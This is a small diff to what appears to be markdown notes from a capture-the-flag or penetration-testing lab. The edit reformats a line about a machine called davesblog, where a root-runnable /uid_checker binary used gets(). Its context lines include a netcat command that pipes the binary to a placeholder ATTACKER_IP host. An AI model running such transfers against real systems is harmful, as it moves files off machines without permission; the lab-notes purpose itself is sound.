@@ -29,7 +29,9 @@ nc -lvnp 4444 > uid_checker
 cat /uid_checker | nc ATTACKER_IP 4444
 ```
 
-Used on: **davesblog** - `/uid_checker` contained `gets()` and could be run as root.
+Used on: **davesblog**
+
+`/uid_checker` contained `gets()` and could be run as root.
 
 ## Exploit Skeleton
 
